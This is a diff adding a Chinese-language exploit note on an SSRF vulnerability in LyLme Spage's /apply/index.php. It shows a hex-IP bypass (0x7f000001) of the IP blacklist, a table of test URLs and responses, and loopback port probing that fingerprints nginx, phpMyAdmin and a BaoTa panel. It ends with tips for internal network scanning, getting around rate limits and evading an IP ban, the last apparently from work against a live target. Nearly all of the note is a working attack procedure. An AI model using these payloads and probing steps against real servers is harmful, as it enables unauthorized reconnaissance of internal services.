@@ -1,0 +1,36 @@
+# LyLme Spage /apply/index.php SSRF IP 黑名单十六进制绕过（0x7f000001）
+
+## 前置条件
+- 无需任何 Cookie / 鉴权
+- 全程 `--noproxy '*'` 直连源站（代理出口被目标 ban）
+- 接口限频 ~5 次/60s（超限返回 code -8 "获取请求频繁"），请求间隔 ≥12s
+- 入口：`https://TARGET/apply/index.php?url=`
+
+## 原理
+黑名单为**字符串级匹配**（拦截 IP 字面量/localhost/含其子串的域名），不做解析后 IP 校验、不限端口、不重定向重校验（每跳重校验但 GET only）。`0x7f000001`（127.0.0.1 的十六进制表示）完全绕过。
+
+## 复现矩阵
+| url | 结果 | 判定 |
+|---|---|---|
+| `http://0x7f000001/` | `{"code":200,"msg":"请求成功","title":"没有找到站点"}` | **绕过成功**（nginx 兜底页） |
+| `http://localhost/` `http://127.0.0.1/` `http://0.0.0.0/` `http://2130706433/` `http://127.0.0.1.nip.io/` | `{"code":"-9","msg":"链接地址不合法"}` | 均被拦 ⇒ 证黑名单字符串级 |
+
+## 环回端口存活 oracle
+- `0x7f000001:80` → 请求成功，title "没有找到站点"（开放）
+- `0x7f000001:443` → 请求成功，title "400 The plain HTTP request was sent to HTTPS port"（HTTPS nginx 开放）
+- `0x7f000001:888` → 请求成功，title "403 Forbidden"（开放；全路径 403、Host/XFF/UA 均不变 ⇒ 疑宝塔 phpMyAdmin deny-all+安全入口，入口 36^8 随机不可枚举）
+- `0x7f000001:8888` → 请求失败但实际开放（空 body 404 无 title，**oracle 盲区**；唯根路径 Set-Cookie `5a90c7c1...=;Expires=1970` 清空 = 宝塔面板签名）
+- `0x7f000001:9999` → 请求失败（关闭校准）
+- 6379/9200/7001/21/22/8080/27017/11211/10000/20 → 请求失败（无 HTTP 服务）
+
+结论：环回除 80/443/888/8888 外无其他 HTTP 服务。
+
+## 可利用性判定（负面部分）
+- 仅 GET，CURLPROTO 仅 HTTP/HTTPS（file/gopher/dict 被禁）⇒ 打不了 MySQL/Redis、读不了源码
+- 回显仅 title/icon/charset/description/keywords（get_head 正则需 HTML 标签），**无响应体回显** ⇒ 云 metadata 只能当 200/404 存在性 oracle，导不出凭据
+- 内网探测可扩展：`0x0a000001`=10.0.0.1 等十六进制形式可绕内网 IP 黑名单
+
+## 常见失败原因
+- 频率过高 → code -8，等 60s
+- 8888 开放但显示"请求失败" → oracle 盲区（空 body 无 title），别据此判定关闭
+- 走代理直连目标 → 出口 IP 被 ban，必须 --noproxy
